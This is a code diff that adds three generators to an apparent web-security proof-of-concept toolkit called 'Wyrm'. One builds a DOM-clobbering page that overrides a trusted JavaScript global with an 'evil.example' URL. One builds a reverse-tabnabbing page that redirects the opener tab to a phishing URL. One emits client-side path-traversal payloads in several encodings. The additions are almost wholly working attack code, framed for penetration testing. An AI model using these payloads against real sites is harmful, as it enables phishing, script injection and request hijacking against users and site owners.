@@ -77,6 +77,48 @@ def postmessage_poc(target_page_url: str, message: str, target_origin: str = "*"
             "});\n</script></body></html>\n")
 
 
+def dom_clobbering_poc(global_name: str, value_url: str = "https://evil.example/x") -> str:
+    """DOM-clobbering PoC: inject named elements that clobber a JS global the app trusts. If the app reads
+    ``window.<global_name>`` (or a nested ``config.url``) expecting a safe default, an attacker-controlled element
+    overrides it — a path to DOM-XSS or config override via HTML injection (no script needed)."""
+    g = _esc(global_name)
+    return (f"<!DOCTYPE html>\n{_BANNER}\n<html><head><meta charset=utf-8><title>Wyrm DOM-clobbering PoC</title></head>"
+            f"<body><h3>DOM-clobbering proof of concept (global <code>{g}</code>)</h3>"
+            "<p>These injected elements override the global an unsafe app reads back:</p>"
+            f"<a id={_attr(global_name)} href={_attr(value_url)}>clobber (simple)</a>\n"
+            f"<form id={_attr(global_name)}><input name='url' value={_attr(value_url)}></form>\n"
+            "<!-- window." + g + " now resolves to the element / its named children, not the app's default -->"
+            "</body></html>\n")
+
+
+def reverse_tabnabbing_poc(phishing_url: str) -> str:
+    """Reverse-tabnabbing PoC: a target page that opens this page via a link without ``rel=noopener`` leaves
+    ``window.opener`` writable, so this page can navigate the ORIGINAL tab to a phishing clone while the user looks
+    at the new tab. Returns the attacker page that redirects the opener."""
+    return (f"<!DOCTYPE html>\n{_BANNER}\n<html><head><meta charset=utf-8><title>Wyrm tabnabbing PoC</title></head>"
+            "<body><h3>Reverse-tabnabbing proof of concept</h3>"
+            "<p>If the target linked here without rel=noopener, the tab it came from is now being redirected.</p>"
+            f"<script>if(window.opener){{try{{window.opener.location={_js_str(phishing_url)};}}catch(e){{}}}}</script>"
+            "</body></html>\n")
+
+
+def cspt_payloads(target_segment: str = "attacker-endpoint") -> list[str]:
+    """Client-side path-traversal (CSPT) payloads: ``../`` sequences for a path parameter that front-end JS
+    concatenates into an API URL, so the fetch is redirected to ``target_segment`` (e.g. an endpoint that reflects
+    an attacker response into a sink). Varies depth and encoding the way browsers/JS normalise differently."""
+    out = []
+    for d in range(1, 6):
+        out.append("../" * d + target_segment)
+        out.append("..%2f" * d + target_segment)
+        out.append("%2e%2e%2f" * d + target_segment)
+    seen, uniq = set(), []
+    for p in out:
+        if p not in seen:
+            seen.add(p)
+            uniq.append(p)
+    return uniq
+
+
 # --- small JS/HTML literal helpers (kept local so the PoCs are self-contained and safely quoted) ---
 def _js_str(s: str) -> str:
     """A safe single-quoted JavaScript string literal for an untrusted value."""
